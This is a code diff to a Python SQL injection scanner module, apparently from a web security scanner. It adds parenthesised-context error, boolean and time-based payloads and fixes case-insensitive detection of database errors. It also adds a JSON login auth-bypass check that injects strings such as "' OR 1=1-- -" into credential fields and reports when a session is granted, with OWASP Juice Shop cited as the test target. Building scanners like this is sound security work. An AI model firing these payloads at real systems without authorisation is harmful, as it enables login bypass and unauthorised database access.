@@ -15,6 +15,7 @@ import sys
 import os
 import re
 import time
+import uuid
 import requests
 import urllib3
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -128,17 +129,47 @@ SQL_ERROR_PATTERNS = {
     ]
 }
 
-# Error-based injection payloads
+# Error-based injection payloads.
+#
+# Covers the three breakout CONTEXTS a parameter's value is commonly used in
+# server-side, not just the bare-single-quote case:
+#   - quoted string:   ... WHERE x = 'INPUT'           -> break with  '
+#   - parenthesised:   ... WHERE x IN ('INPUT')  /  LIKE ('%INPUT%')
+#                      (the shape OWASP Juice Shop's /rest/products/search uses)
+#                      -> needs  ')  or  '))  to break out; a lone ' just
+#                      errors-free or returns clean, so the paren variants are
+#                      not optional — without them that whole class is missed.
+#   - numeric/unquoted: ... WHERE id = INPUT           -> break with bare OR/AND
+#
+# Comments use "-- -" (dash-space-dash): MySQL requires whitespace after "--"
+# for it to start a comment at all, and the trailing "-" gives that comment a
+# body so a stray following char can't un-comment it.
+#
+# Deliberately NO stacked/destructive payloads (e.g. "'; DROP TABLE ..."):
+# this module's contract is read-only probes, and a driver that allows stacked
+# queries would actually execute a DROP against a live target. Error-based
+# detection never needs to modify data — a malformed quote/paren is enough to
+# surface a DB error.
 ERROR_PAYLOADS = [
     "'",
     "\"",
+    "')",
+    "\")",
+    "'))",
+    "\"))",
     "' OR '1'='1",
     "\" OR \"1\"=\"1",
-    "' OR '1'='1' --",
-    "1' ORDER BY 1--",
-    "1' UNION SELECT NULL--",
-    "'; DROP TABLE test--",
-    "1 AND 1=CONVERT(int,(SELECT @@version))--",
+    "') OR ('1'='1",
+    "')) OR (('1'='1",
+    "' OR '1'='1' -- -",
+    "') OR ('1'='1' -- -",
+    " OR 1=1-- -",
+    "1' ORDER BY 1-- -",
+    "1') ORDER BY 1-- -",
+    "1' UNION SELECT NULL-- -",
+    "1') UNION SELECT NULL-- -",
+    "1)) UNION SELECT NULL-- -",
+    "1 AND 1=CONVERT(int,(SELECT @@version))-- -",
 ]
 
 # Boolean-based injection pairs (true_payload, false_payload).
@@ -161,9 +192,15 @@ BOOLEAN_PAIRS = [
     ("' AND '1'='1", "' AND '1'='2"),
     ("\" AND \"1\"=\"1", "\" AND \"1\"=\"2"),
     (" AND 1=1", " AND 1=2"),
-    ("' OR '1'='1' --", "' OR '1'='2' --"),
-    ("\" OR \"1\"=\"1\" --", "\" OR \"1\"=\"2\" --"),
-    (" OR 1=1 --", " OR 1=2 --"),
+    # Parenthesised context (value used inside IN(...)/LIKE(...)/a function
+    # call) — the AND-based pair above can't break out of a closing paren, so
+    # a blind-SQLi point that only exists in that context was invisible.
+    ("') AND ('1'='1", "') AND ('1'='2"),
+    ("')) AND (('1'='1", "')) AND (('1'='2"),
+    ("' OR '1'='1' -- -", "' OR '1'='2' -- -"),
+    ("\" OR \"1\"=\"1\" -- -", "\" OR \"1\"=\"2\" -- -"),
+    ("') OR ('1'='1' -- -", "') OR ('1'='2' -- -"),
+    (" OR 1=1 -- -", " OR 1=2 -- -"),
 ]
 
 # Time-based payloads as templates: {n} is the sleep length in seconds, so the
@@ -173,13 +210,63 @@ BOOLEAN_PAIRS = [
 TIME_PAYLOAD_TEMPLATES = [
     ("MySQL", "' OR SLEEP({n}) -- "),
     ("MySQL", "\" OR SLEEP({n}) -- "),
+    # Parenthesised-context variants (value inside IN(...)/LIKE(...)/func()):
+    # a lone "' OR SLEEP" can't break out of a trailing ")", so these cover the
+    # same context the error/boolean paren payloads above do.
+    ("MySQL", "') OR SLEEP({n})-- -"),
+    ("MySQL", "')) OR SLEEP({n})-- -"),
+    (" (numeric) ", " OR SLEEP({n})-- -"),
     ("MSSQL", "'; WAITFOR DELAY '0:0:{n}' -- "),
+    ("MSSQL", "') WAITFOR DELAY '0:0:{n}'-- -"),
     ("PostgreSQL", "'; SELECT pg_sleep({n}) -- "),
+    ("PostgreSQL", "') OR pg_sleep({n})-- -"),
 ]
 # Control stays fast; short and long must be separated by (LONG-SHORT) seconds.
 TIME_CONTROL_N = 0
 TIME_SHORT_N = 3
 TIME_LONG_N = 6
+
+
+# ── JSON auth-bypass SQLi (SPA login endpoints) ──────────────────────────────
+# The headline SPA/API SQLi — a login endpoint that takes a JSON body and
+# concatenates the identifier straight into its auth query — produces NO SQL
+# error and NO response-length tell: it just SUCCEEDS, returning a token/
+# session the benign request didn't get. None of the error/boolean/time checks
+# above can see that (they look for errors or content diffs, not an auth-state
+# transition), and the endpoint has no URL/form parameter for them to target in
+# the first place — it's a JSON body discovered from a JS bundle. This check
+# exists specifically for that class (e.g. OWASP Juice Shop's POST
+# /rest/user/login with {"email":"' OR 1=1--"}).
+LOGIN_PATH_HINTS = ("login", "signin", "sign-in", "authenticate", "/auth",
+                    "session", "/token", "logon")
+# Common JSON credential field-name shapes, tried in order. We don't know the
+# real schema for a JS-discovered endpoint, so a small, high-likelihood set is
+# tried rather than blind-guessing every field name.
+CRED_FIELD_SHAPES = [
+    ("email", "password"),
+    ("username", "password"),
+    ("user", "password"),
+    ("email", "pass"),
+    ("login", "password"),
+    ("identifier", "password"),
+]
+# Classic auth-bypass payloads placed in the identifier field. Read-only: they
+# change the WHERE clause's truth, they don't modify data.
+AUTH_BYPASS_PAYLOADS = [
+    "' OR 1=1-- -",
+    "' OR '1'='1",
+    "') OR ('1'='1'-- -",
+    "' OR 1=1#",
+    "admin'-- -",
+]
+# Body indicators that a response represents an AUTHENTICATED session — a
+# token, a JWT, or an explicit success flag. Matched case-insensitively.
+# (Session cookies are checked separately, via the Set-Cookie header.)
+AUTH_SUCCESS_INDICATORS = ("token", "jwt", "\"authentication\"", "access_token",
+                           "id_token", "\"bearer\"", "\"success\":true",
+                           "\"authenticated\":true")
+# Set-Cookie names that look like a granted session (vs a CSRF/analytics cookie).
+SESSION_COOKIE_HINTS = ("session", "sess", "auth", "token", "sid", "jwt", "connect.sid")
 
 
 class SQLiScannerModule(BaseModule):
@@ -199,11 +286,21 @@ class SQLiScannerModule(BaseModule):
         return "SQL Injection Scanner"
 
     def _detect_sql_error(self, response_text):
-        """Check if response contains SQL error patterns."""
-        text_lower = response_text.lower()
+        """Check if response contains SQL error patterns.
+
+        Case-insensitive against the RAW response. Several entries in
+        SQL_ERROR_PATTERNS carry real uppercase (SQLITE_ERROR, ORA-NNNNN,
+        VIEWSTATE-style tokens, ...). The old code lowercased the response but
+        left the patterns uppercase and did a case-sensitive match, so those
+        patterns could NEVER fire — a verbatim, clearly-exposed DB error went
+        undetected. Confirmed against OWASP Juice Shop: its /rest/products/
+        search?q= returns a literal "SQLITE_ERROR: SELECTs to the left and
+        right of UNION do not have the same number of result columns" on a
+        UNION-based payload, which this silently missed until now.
+        """
         for db_type, patterns in SQL_ERROR_PATTERNS.items():
             for pattern in patterns:
-                if re.search(pattern, text_lower):
+                if re.search(pattern, response_text, re.IGNORECASE):
                     return db_type
         return None
 
@@ -277,6 +374,132 @@ class SQLiScannerModule(BaseModule):
                         severity="Critical"
                     )
                     break
+        return findings
+
+    def _looks_like_login_endpoint(self, url):
+        return any(hint in urlparse(url).path.lower() for hint in LOGIN_PATH_HINTS)
+
+    @staticmethod
+    def _looks_authenticated(status, text, set_cookie):
+        """A response that granted a session: an auth token/flag in the body,
+        or a session-looking Set-Cookie. Deliberately a low bar — the
+        auth-bypass check relies on a TRANSITION (benign refused, payload
+        granted), so a broad 'looks authenticated' that also matches the
+        benign response just means no transition and no finding, never a
+        false positive."""
+        t = (text or "").lower()
+        if any(ind in t for ind in AUTH_SUCCESS_INDICATORS):
+            return True
+        sc = (set_cookie or "").lower()
+        if sc:
+            cookie_name = sc.split("=", 1)[0]
+            if any(k in cookie_name for k in SESSION_COOKIE_HINTS):
+                return True
+        return False
+
+    def _auth_post(self, url, body):
+        """
+        Fresh, cookie-less JSON POST. Each benign/bypass/confirm request in the
+        auth-bypass check MUST be independent: a successful bypass that sets a
+        session cookie must not carry over and make the next benign request
+        look authenticated. Also ignores the crawl's configured
+        --session-cookie on purpose — the whole question is whether valid
+        credentials are required, which an already-authenticated session would
+        mask. Returns (status, text, set_cookie) or None on a network error.
+        """
+        s = requests.Session()
+        ua = self.session.headers.get("User-Agent", "")
+        if ua:
+            s.headers["User-Agent"] = ua
+        api_key = self.config.get("api_key", "")
+        if api_key:
+            s.headers[self.config.get("api_key_header", "X-WorldMonitor-Key")] = api_key
+        try:
+            resp = s.post(url, json=body, timeout=self.req_timeout, verify=False)
+            return resp.status_code, (resp.text or ""), (resp.headers.get("Set-Cookie") or "")
+        except requests.RequestException:
+            return None
+        finally:
+            s.close()
+
+    def _test_json_auth_bypass(self, url):
+        """
+        SQLi authentication bypass on a JSON login endpoint, detected by an
+        auth-state TRANSITION rather than an error signature or a content diff
+        (the error/boolean/time checks can't see this class: a bypass produces
+        no DB error and no length tell — the request just succeeds).
+
+        For each common credential field-shape: send a benign request with a
+        random, definitely-wrong password; it must be REFUSED. Then send the
+        same request with a classic SQLi auth-bypass payload in the identifier
+        field; if it is now GRANTED a session the benign request never got,
+        that is the bypass. A random wrong password means any success is the
+        injection's doing, not valid creds; re-confirming the benign refusal
+        on a fresh session rules out a flaky backend or an account coming
+        alive mid-scan. This is the OWASP Juice Shop POST /rest/user/login
+        {"email":"' OR 1=1--"} class.
+        """
+        findings = []
+        if not self._looks_like_login_endpoint(url):
+            return findings
+
+        wrong_pw = "Nyxel!" + uuid.uuid4().hex[:12]  # not any real account's password
+
+        for id_field, pw_field in CRED_FIELD_SHAPES:
+            benign_id = "nyxel_probe_" + uuid.uuid4().hex[:8] + "@example.invalid"
+            benign_body = {id_field: benign_id, pw_field: wrong_pw}
+
+            benign = self._auth_post(url, benign_body)
+            if benign is None:
+                continue
+            b_status, b_text, b_cookie = benign
+            # This field-shape isn't the one the endpoint expects (wrong field
+            # names / wrong method) — don't read a 404/405 as anything.
+            if b_status in (404, 405):
+                continue
+            # Benign wrong creds already look authenticated => this endpoint
+            # isn't gating on credentials at all; not a SQLi-bypass signal.
+            if self._looks_authenticated(b_status, b_text, b_cookie):
+                continue
+
+            for payload in AUTH_BYPASS_PAYLOADS:
+                bypass_body = {id_field: payload, pw_field: wrong_pw}
+                bypass = self._auth_post(url, bypass_body)
+                if bypass is None:
+                    continue
+                p_status, p_text, p_cookie = bypass
+                if not (p_status == 200 and self._looks_authenticated(p_status, p_text, p_cookie)):
+                    continue
+
+                # Confirm the benign request is STILL refused (fresh session),
+                # so a transient backend state can't masquerade as a bypass.
+                confirm = self._auth_post(url, benign_body)
+                if confirm is not None:
+                    c_status, c_text, c_cookie = confirm
+                    if self._looks_authenticated(c_status, c_text, c_cookie):
+                        continue  # benign now succeeds too — not credential-gated
+
+                findings.append({
+                    "type": "json_auth_bypass",
+                    "identifier_field": id_field,
+                    "payload": payload,
+                    "url": url,
+                    "method": "POST",
+                })
+                req_data = {
+                    "url": url, "method": "POST",
+                    "headers": {"Content-Type": "application/json"},
+                    "data": bypass_body,
+                }
+                self.log_poc_event(
+                    "SQL_Injection", req_data,
+                    f"SQLi authentication bypass at POST {url} — a benign credential request "
+                    f"(random wrong password) was refused, but injecting {payload!r} into the "
+                    f"'{id_field}' field returned an authenticated session the benign request "
+                    f"never got",
+                    severity="Critical",
+                )
+                return findings  # one confirmed bypass is definitive
         return findings
 
     def _test_error_based(self, base_url, params, baseline_text=""):
@@ -741,6 +964,7 @@ class SQLiScannerModule(BaseModule):
             "post_forms": [],
             "boolean_based_forms": [],
             "json_body_injection": [],
+            "json_auth_bypass": [],
             "summary": "",
         }
 
@@ -804,13 +1028,18 @@ class SQLiScannerModule(BaseModule):
                     url, json_target["method"], json_target["example"], json_target["string_fields"]
                 ))
 
+            # Auth-bypass on JSON login endpoints (incl. JS-discovered SPA
+            # endpoints with no URL/form param for the checks above to target).
+            all_findings["json_auth_bypass"].extend(self._test_json_auth_bypass(url))
+
         if json_body_targets:
             print(f"    [SQLi Scanner] Tested {len(json_body_targets)} schema-discovered JSON request "
                   f"body endpoint(s) (OpenAPI-derived, not URL/form params).")
 
         total = (len(all_findings["error_based"]) + len(all_findings["boolean_based"]) +
                  len(all_findings["time_based"]) + len(all_findings["post_forms"]) +
-                 len(all_findings["boolean_based_forms"]) + len(all_findings["json_body_injection"]))
+                 len(all_findings["boolean_based_forms"]) + len(all_findings["json_body_injection"]) +
+                 len(all_findings["json_auth_bypass"]))
 
         if total > 0:
             all_findings["summary"] = f"Found {total} potential SQL injection vulnerabilities"
